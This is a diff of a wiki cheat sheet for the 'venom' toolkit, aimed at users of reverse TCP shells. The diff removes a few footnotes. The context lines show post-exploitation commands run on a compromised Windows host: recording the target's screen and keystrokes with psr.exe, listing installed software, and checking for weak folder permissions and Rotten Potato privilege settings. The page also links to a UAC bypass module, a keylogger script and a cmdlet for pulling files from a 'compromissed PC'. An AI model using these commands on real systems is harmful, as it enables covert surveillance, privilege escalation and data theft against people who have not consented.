@@ -30,10 +30,6 @@
 |Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
 |psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and<br />keystrokes for 4 seconds and<br />save to **`$Env:TMP\SHot.zip`**|
 
-**(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.<br />
-**(\*\*)** Requires files manual download from target host.<br />
-**(\*\*\*)** Requires administrator privileges on rev tcp shell<br />
-
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
@@ -86,7 +82,6 @@
 |icacls $env:programfiles\* > $env:tmp\WeakDirs.txt;$check_ACL = get-content $env:tmp\WeakDirs.txt\|findstr /I /C:"Everyone:"\|findstr /I /C:"(F)";If($check_ACL){Get-Content $env:tmp\WeakDirs.txt;remove-item $env:tmp\WeakDirs.txt -Force}|List Folder(s) Weak Permissions Recursive.|
 |cmd /R whoami /priv\|findstr /i /C:"SeImpersonatePrivilege" /C:"SeAssignPrimaryPrivilege" /C:"SeTcbPrivilege" /C:"SeBackupPrivilege" /C:"SeRestorePrivilege" /C:"SeCreateTokenPrivilege" /C:"SeLoadDriverPrivilege" /C:"SeTakeOwnershipPrivilege" /C:"SeDebugPrivileges" > dellog.txt;$check_ACL = get-content dellog.txt\|findstr /i /C:"Enabled";If($check_ACL){echo "[i] Rotten Potato Vulnerable Settings Found [Enabled] ..`n" > test.txt;Get-Content test.txt;Remove-Item test.txt -Force;Get-Content dellog.txt;remove-item dellog.txt -Force}|Search for Rotten Potato Vulnerability.|
 
-
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
@@ -99,8 +94,6 @@
 |[CompDefault.ps1](https://github.com/r00t-3xp10it/venom/blob/master/bin/meterpeter/mimiRatz/CompDefault.ps1)|UAC bypass module or to execute one command with high privileges (Admin)|
 |[keylooger.ps1](https://github.com/r00t-3xp10it/venom/blob/master/bin/meterpeter/mimiRatz/keylooger.ps1)|Standalone Powershell Script to Capture keyboard keystrokes **(\*\*)**|
 |[webserver.ps1](https://github.com/r00t-3xp10it/venom/blob/master/aux/webserver.ps1)|CmdLet to download files from compromissed PC|
-
-**(\*\*)** Requires files manual download from target host.<br />
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
